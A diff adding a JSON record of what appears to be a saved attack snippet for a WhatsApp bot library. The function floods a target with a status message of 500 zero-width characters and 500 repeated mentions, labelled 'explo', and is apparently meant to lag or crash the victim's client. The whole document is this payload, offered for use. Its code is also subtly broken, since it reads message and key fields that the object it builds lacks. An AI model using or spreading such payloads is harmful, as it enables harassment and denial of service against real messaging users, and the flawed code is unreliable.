@@ -1,0 +1,9 @@
+[
+  {
+    "name": "celah",
+    "fnName": "zalyndelaytagsw",
+    "code": "async function zalyndelaytagsw(sock, target) {\nconst msg = {\n  extendedTextMessage: {\n    text: \"zalyn imup explo\" + \"\\u200b\".repeat(500),\n    contextInfo: {\n      mentionedJid: Array.from({ length: 500 }, () => target),\n      groupMentions: [],\n      forwardingScore: 127,\n      isForwarded: true\n    }\n  }\n}\nawait sock.relayMessage(\"status@broadcast\", msg.message, {\n    messageId: msg.key.id,\n    statusJidList: [target],\n    additionalNodes: [\n      {\n        tag: \"meta\",\n        attrs: {},\n        content: [\n          {\n            tag: \"mentioned_users\",\n            attrs: {},\n            content: [\n              {\n                tag: \"to\",\n                attrs: { jid: target },\n                content: undefined\n              }\n            ]\n          }\n        ]\n      }\n    ]\n  });\n}",
+    "size": 800,
+    "savedAt": 1798513208905
+  }
+]
